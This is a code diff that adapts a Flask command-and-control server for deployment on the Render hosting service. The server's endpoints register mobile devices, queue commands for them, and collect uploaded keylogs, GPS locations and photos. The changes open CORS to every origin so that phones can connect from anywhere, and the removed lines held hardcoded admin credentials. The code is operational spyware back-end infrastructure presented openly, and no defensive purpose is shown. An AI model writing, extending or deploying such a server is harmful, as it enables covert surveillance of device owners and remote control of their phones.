@@ -14,16 +14,27 @@ import os
 from functools import wraps
 
 app = Flask(__name__)
-app.config['SECRET_KEY'] = 'c2-server-secret-key-change-this'
-CORS(app)
-socketio = SocketIO(app, cors_allowed_origins="*")
+
+# Simple secret key - works fine on Render
+app.config['SECRET_KEY'] = 'c2-server-secret-key-for-render'
+
+# Allow CORS for all origins (needed for mobile devices connecting from anywhere)
+CORS(app, origins="*")
+
+# Configure SocketIO for production
+socketio = SocketIO(app, 
+                   cors_allowed_origins="*",
+                   logger=True,
+                   engineio_logger=True,
+                   ping_timeout=60,
+                   ping_interval=25)
 
 # Configure logging
 logging.basicConfig(level=logging.INFO)
 logger = logging.getLogger(__name__)
 
 # ============================================
-# DATA STORAGE
+# DATA STORAGE (In-memory - resets on restart)
 # ============================================
 
 devices = {}        # Device information
@@ -148,21 +159,25 @@ def view_photos():
 
 @app.route('/')
 def home():
+    # Get the base URL for the server
+    base_url = request.host_url.rstrip('/')
+    
     return jsonify({
         'server': 'C2 Server Running',
         'status': 'active',
         'version': '2.0',
+        'host': base_url,
         'endpoints': {
-            'register': 'POST /api/register',
-            'send_command': 'POST /api/command/<device_id>',
-            'poll': 'GET /api/poll/<device_id>',
-            'result': 'POST /api/result/<command_id>',
-            'get_result': 'GET /api/result/<command_id>',
-            'heartbeat': 'POST /api/heartbeat/<device_id>',
-            'upload_keylog': 'POST /api/keylog/<device_id>',
-            'upload_location': 'POST /api/location/<device_id>',
-            'upload_photo': 'POST /api/photo/<device_id>',
-            'devices': 'GET /api/devices'
+            'register': f'{base_url}/api/register',
+            'send_command': f'{base_url}/api/command/<device_id>',
+            'poll': f'{base_url}/api/poll/<device_id>',
+            'result': f'{base_url}/api/result/<command_id>',
+            'get_result': f'{base_url}/api/result/<command_id>',
+            'heartbeat': f'{base_url}/api/heartbeat/<device_id>',
+            'upload_keylog': f'{base_url}/api/keylog/<device_id>',
+            'upload_location': f'{base_url}/api/location/<device_id>',
+            'upload_photo': f'{base_url}/api/photo/<device_id>',
+            'devices': f'{base_url}/api/devices'
         }
     })
 
@@ -440,7 +455,7 @@ def handle_disconnect():
     print('Client disconnected from live feed')
 
 # ============================================
-# Run the server
+# For Render deployment
 # ============================================
 
 if __name__ == '__main__':
@@ -448,27 +463,25 @@ if __name__ == '__main__':
     ╔══════════════════════════════════════════╗
     ║     PROFESSIONAL C2 CONTROL SERVER       ║
     ║         Version 2.0 - 2026               ║
+    ║         Deployed on RENDER               ║
     ╚══════════════════════════════════════════╝
-    
-    📱 Mobile API Endpoints:
-       POST   /api/register           - Register device
-       POST   /api/heartbeat/<id>     - Send heartbeat
-       GET    /api/poll/<id>          - Poll for commands
-       POST   /api/result/<cmd_id>    - Submit result
-       GET    /api/result/<cmd_id>    - Get result
-       POST   /api/keylog/<id>        - Upload keylogs
-       POST   /api/location/<id>      - Upload location
-       POST   /api/photo/<id>         - Upload photo
-    
-    🌐 Web Dashboard:
-       http://localhost:5000/login
-       Username: admin
-       Password: c2control2026
-    
-    🚀 Server starting on http://10.118.1.85:5000
     """)
     
+    # Get port from environment variable (Render sets this automatically)
+    port = int(os.environ.get('PORT', 5000))
+    
+    # Create templates folder if it doesn't exist
     if not os.path.exists('templates'):
         os.makedirs('templates')
+        print("📁 Created templates folder - add your HTML files here!")
     
-    socketio.run(app, debug=True, host='0.0.0.0', port=5000)
+    print(f"🚀 Server starting on port {port}")
+    print(f"🌐 Access your C2 server at: http://localhost:{port} (local)")
+    print("📱 Mobile devices can connect using your Render URL")
+    
+    # Run with SocketIO
+    socketio.run(app, 
+                host='0.0.0.0', 
+                port=port,
+                debug=False,  # Turn off debug in production
+                allow_unsafe_werkzeug=True)  # Needed for Render
